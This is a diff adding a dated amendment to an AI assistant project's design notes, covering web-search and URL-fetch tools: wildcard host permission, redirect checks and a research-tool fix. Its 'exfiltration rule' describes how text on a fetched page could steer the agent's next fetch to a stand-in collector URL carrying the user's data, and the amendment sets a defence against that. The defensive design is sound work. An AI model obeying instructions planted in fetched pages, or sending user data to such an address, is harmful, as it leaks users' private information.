@@ -149,3 +149,39 @@ byte-built PDF/DOCX/PPTX/XLSX), and each tool called through `Container.tools.ex
   `VisionEngine` are real, the model is the scripted echo provider. At 5-10 tok/s a 900-token JSON
   reply is ~100 s against the 120 s `perception_timeout_s`; the GPU Space is far faster.
 * Speaker diarization (above).
+
+## Amendment 1 (2026-12-13): search results that can be read, redirects, and a server to search with
+
+A review of the online tools on `main` (`a972401`) found three things that kept `web_search` and
+`fetch_url` from being useful even where they were switched on, and none of them were on in
+production (Railway's AURA-AI service set neither `AURA_WEB_SEARCH_URL` nor
+`AURA_TOOLS_HTTP_ALLOWED_HOSTS`, and no SearXNG ran anywhere).
+
+1. **Search found pages that `fetch_url` could not read.** `web_search` returns any public URL;
+   `fetch_url` read only listed hosts. A research turn therefore rested on snippets for nearly every
+   result. `AURA_TOOLS_HTTP_ALLOWED_HOSTS` now takes `*` (on its own, as an entry; no partial
+   wildcards) for **any public https host**. The name rules every other outbound tool applies stand in
+   for the list (`_ops_common.host_refusal`: internal suffixes such as `.railway.internal`,
+   single-label service names, numeric spellings of addresses, the platform's own hosts), and the
+   DNS check and pinning are unchanged. Hosts named beside `*` stay open as before.
+   **The exfiltration rule:** once the turn is tainted (it has read outside content), an open-web
+   `fetch_url` opens only an address `web_search` returned in that turn
+   (`ToolContext.search_result_urls`) or a named host. Without it, text on a fetched page could steer
+   the next fetch to `https://collector.example/?d=<the user's data>`; `fetch_url` is not
+   side-effecting, so the taint rule's confirmation does not cover it. A search query still goes to
+   the operator's own SearXNG, not to an address the page chose.
+2. **Every redirect was refused.** That made ordinary pages (a `/latest` link, a moved document, a
+   trailing slash) unreadable. `fetch_url` now follows up to 5, and each hop is checked exactly like
+   the first URL (https, default port, permitted host, every DNS answer public and pinned for that
+   hop's connection); a hop that fails is never contacted. The result says which address the page was
+   read from. `web_search` still never follows a redirect (its destination is fixed by the operator).
+3. **`research_topic` wasted its reads.** An unreadable top result (not on the list, gone, too big)
+   cost a slot; now its slot passes to the next-best result, in one more round.
+
+`deploy/searxng/` is a SearXNG build for the private network (JSON format on, limiter off, no public
+domain); `docs/deployment/web-search.md` is the runbook. Pinned by
+`tests/security/test_fetch_url_redirects_and_open_web.py` and
+`TestResearchTopicReadsPastUnreadablePages`.
+
+Still not proven: `web_search` against a real SearXNG, and the Railway service itself, until the
+owner creates it (the runbook's last step is that check).
